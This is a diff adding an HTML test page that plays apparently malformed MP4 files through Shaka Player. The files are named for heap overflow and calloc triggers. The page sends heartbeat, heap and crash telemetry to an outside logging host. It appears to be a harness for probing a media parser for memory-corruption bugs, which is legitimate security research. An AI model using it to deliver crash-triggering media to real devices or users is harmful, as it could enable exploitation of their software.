@@ -1,0 +1,128 @@
+<!DOCTYPE html>
+<html><head><meta charset="utf-8"><title>castlab v17</title></head>
+<body><script>
+(function(){
+  var BEACON="https://cast.001060.xyz/log", RUN="v17-"+Date.now();
+  function log(kind,obj){
+    try{var b={run:RUN,kind:kind,t:Date.now()};
+      for(var k in obj) if(Object.prototype.hasOwnProperty.call(obj,k)) b[k]=obj[k];
+      fetch(BEACON,{method:"POST",headers:{"Content-Type":"application/json"},body:JSON.stringify(b)});
+    }catch(e){}
+  }
+  // --- Worker heartbeat: independent event loop in the SAME renderer process.
+  // If the process dies, worker heartbeats stop AND its sockets close.
+  // If the main thread spins/starves, worker beats keep arriving.
+  try{
+    var wsrc = "var n=0; setInterval(function(){ n++; postMessage({hb:n}); }, 700);";
+    var blob = new Blob([wsrc], {type:"application/javascript"});
+    var hbWorker = new Worker(URL.createObjectURL(blob));
+    window.__hb = 0;
+    hbWorker.onmessage = function(e){ window.__hb = e.data.hb; };
+    hbWorker.onerror = function(e){ log("worker",{ev:"err",m:String(e.message||"").slice(0,80)}); };
+    log("worker",{ev:"started"});
+  }catch(e){ log("worker",{ev:"start_err",e:String(e).slice(0,80)}); }
+  // --- lifecycle: did the page get torn down or reloaded? -------------------
+  try{
+    var nbo = parseInt(sessionStorage.getItem("boots")||"0",10)+1;
+    sessionStorage.setItem("boots", String(nbo));
+    log("pageinfo",{boots_session:nbo, nav: (performance.navigation&&performance.navigation.type), t:Date.now()});
+    window.addEventListener("pagehide", function(){ log("lifecycle",{ev:"pagehide",boots:nbo}); });
+    window.addEventListener("beforeunload", function(){ log("lifecycle",{ev:"beforeunload",boots:nbo}); });
+    document.addEventListener("visibilitychange", function(){ log("lifecycle",{ev:"vis:"+document.visibilityState,boots:nbo}); });
+  }catch(e){}
+  // --- independent liveness signal: heartbeat + heap gauge -----------------
+  function heapMB(){ try{ return Math.round((performance.memory.usedJSHeapSize||0)/1048576); }catch(e){ return -1; } }
+  var hbCount=0, hbTimer=setInterval(function(){ hbCount++; log("beat",{n:hbCount,heap:heapMB(),w:window.__hb|0}); },2000);
+  window.onerror=function(m,s,l){log("js_error",{msg:String(m).slice(0,220),line:l});};
+  window.addEventListener("unhandledrejection",function(e){log("promise_reject",{r:String(e.reason&&e.reason.code||e.reason).slice(0,160)});});
+
+  var FILES = "q0_control.mp4,f1_padded_garbage.mp4,f2_small_valid.mp4,m1_sgpd_calloc.mp4,m2_subs_overflow.mp4,m3_stss_overflow.mp4,m4_ctts_overflow.mp4,m5_offset_shift.mp4";
+  var list = FILES ? FILES.split(",") : [];
+  var B="http://192.168.9.72:8094/play/";
+
+  function loadScript(url,cb){
+    var sc=document.createElement("script");
+    sc.src=url; sc.onload=function(){cb&&cb(null);};
+    sc.onerror=function(e){cb&&cb("loadfail");};
+    document.head.appendChild(sc);
+  }
+  log("boot",{n:list.length,files:list.join(",")});
+
+  // ---- raw range-fetch probe (no player): isolates fetch/cache layer ----
+  function rawProbe(name, idx){
+    var url = (name.indexOf("F:")===0) ? B+name.slice(2) : B+name;
+    var t0=Date.now();
+    log("case_begin",{i:idx,name:name,phase:"rawfetch"});
+    fetch(url,{headers:{Range:"bytes=0-1023"}}).then(function(r){
+      log("raw",{step:"head",status:r.status,len:(r.headers.get("content-length")||"")});
+      return r.arrayBuffer();
+    }).then(function(ab){
+      log("raw",{step:"first1k",bytes:ab.byteLength,ms:Date.now()-t0});
+      var offs=[[1024,20972256],[20972257,20972732],[20972733,21004785],[0,1048575]];
+      var i=0;
+      (function nx(){
+        if(i>=offs.length){ log("raw",{step:"done",ms:Date.now()-t0}); return; }
+        var o=offs[i++], st=Date.now();
+        fetch(url,{headers:{Range:"bytes="+o[0]+"-"+o[1]}}).then(function(r){
+          return r.arrayBuffer().then(function(b2){
+            log("raw",{step:"range",a:o[0],b:o[1],status:r.status,
+                       got:b2.byteLength,ms:Date.now()-st});
+            setTimeout(nx,200);
+          });
+        }).catch(function(e){ log("raw",{step:"range_err",a:o[0],b:o[1],e:String(e).slice(0,80)}); });
+      })();
+    }).catch(function(e){ log("raw",{step:"err",e:String(e).slice(0,120)}); });
+  }
+  if (list.length && list[0].indexOf("F:")===0){
+    var j=0;
+    (function nx2(){
+      if(j>=list.length){ log("all_done",{total:list.length,mode:"raw"}); return; }
+      rawProbe(list[j], j); j++; setTimeout(nx2, 6000);
+    })();
+    return;
+  }
+  loadScript("https://unpkg.com/shaka-player@4.15.56/dist/shaka-player.compiled.js", function(e){
+    if(e){ log("fatal",{e:"no_shaka"}); return; }
+    var i=0;
+    function next(){
+      if(i>=list.length){ log("all_done",{total:list.length}); return; }
+      var name=list[i], idx=i;
+      var t0=Date.now(), done=false;
+      var v=document.createElement("video"); document.body.appendChild(v);
+      var pl;
+      try{ pl=new shaka.Player(v); }catch(err){ log("case",{i:idx,name:name,phase:"new_player",
+        err:String(err&&err.message||err).slice(0,200),ms:Date.now()-t0}); v.remove(); i++; next(); return; }
+      pl.configure({streaming:{rebufferingGoal:0.1,bufferingGoal:0.5,disableStream:true}});
+      log("case_begin",{i:idx,name:name,heap:heapMB(),beats:hbCount});
+      var to=setTimeout(function(){
+        if(done) return; done=true;
+        log("case",{i:idx,name:name,result:"TIMEOUT",ms:Date.now()-t0,heap:heapMB(),beats:hbCount});
+        try{pl.destroy();}catch(e){} v.remove(); i++; setTimeout(next,300);
+      }, 20000);
+      try{
+        var _ua=pl.getBandwidthEstimator&&pl.getBandwidthEstimator();
+        var vbuf=v.buffered;
+        setInterval(function(){
+          try{ var b=v.buffered; var tot=0; for(var q=0;q<b.length;q++) tot+=b.end(q)-b.start(q);
+               log("buf",{name:name,seg:b.length,tot:Math.round(tot*100)/100,heap:heapMB()}); }catch(e){}
+        },3000);
+      }catch(e){}
+      pl.load(B+name).then(function(){
+        if(done) return; done=true; clearTimeout(to);
+        log("case",{i:idx,name:name,result:"LOADED",ms:Date.now()-t0,heap:heapMB(),beats:hbCount,
+                    dur:v.duration,w:v.videoWidth});
+        try{pl.destroy();}catch(e){} v.remove(); i++; setTimeout(next,300);
+      }).catch(function(err){
+        if(done) return; done=true; clearTimeout(to);
+        var d=(err&&err.data)||{};
+        log("case",{i:idx,name:name,result:"ERR",ms:Date.now()-t0,heap:heapMB(),beats:hbCount,
+                    code:String(err&&err.code||err).slice(0,80),
+                    cat:String(d.category||"").slice(0,40),
+                    detail:String(d.details||"").slice(0,180)});
+        try{pl.destroy();}catch(e2){} v.remove(); i++; setTimeout(next,300);
+      });
+    }
+    next();
+  });
+})();
+</script></body></html>
